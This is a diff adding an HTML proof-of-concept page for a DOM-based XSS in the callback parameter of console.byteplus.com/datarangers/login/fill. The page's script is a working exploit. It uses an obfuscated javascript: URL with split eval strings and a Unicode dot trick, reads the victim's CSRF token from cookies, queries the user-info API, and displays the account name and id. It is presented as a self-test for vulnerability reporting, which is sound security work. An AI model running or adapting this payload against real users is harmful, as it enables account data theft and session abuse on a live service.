@@ -1,0 +1,22 @@
+<!doctype html>
+<html lang="en"><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>PoC: DOM XSS in console.byteplus.com /datarangers/login/fill</title>
+<style>body{font:16px sans-serif;max-width:720px;margin:60px auto}button{font-size:18px;padding:12px 24px}</style></head>
+<body>
+<h1>PoC: DOM XSS in /datarangers/login/fill (callback)</h1>
+<p>Security test for use with your own BytePlus test account only. One click opens a window on console.byteplus.com/datarangers/verify, which unlocks the form for 24 hours. After 8 seconds the same window goes to /datarangers/login/fill with a script URL in <code>callback</code>. The script runs when the form is submitted, and shows the origin and the account name in an alert. It sends nothing anywhere.</p>
+<button id="go">Start</button> <span id="s"></span>
+<script>
+var js = "fetch('/datarangers/api/user/baseinfo',{headers:{'x-caller':'portal','x-csrf-token':document.cookie.match(/csrfToken=([^;]+)/)[1]}}).then(function(r){return r.json()}).then(function(j){alert(document.domain+' | user '+j.data.username+' | id '+j.data.user_id)})";
+var cb = 'JAVASCRIPT://console\u3002byteplus\u3002com/%0avoid this["ev"+"al"](this["decodeU"+"RIComponent"](this["loca"+"tion"]["ha"+"sh"]["sli"+"ce"](1)))';
+var base = 'https://console.byteplus.com/datarangers';
+document.getElementById('go').onclick = function () {
+  var w = window.open(base + '/verify?token=poc', 'poc');
+  document.getElementById('s').textContent = 'Step 1: /verify opened';
+  setTimeout(function () {
+    w.location = base + '/login/fill?isUserOld=true&callback=' + encodeURIComponent(cb) + '#' + encodeURIComponent(js);
+    document.getElementById('s').textContent = 'Step 2: /login/fill opened, submit the form there';
+  }, 8000);
+};
+</script>
+</body></html>
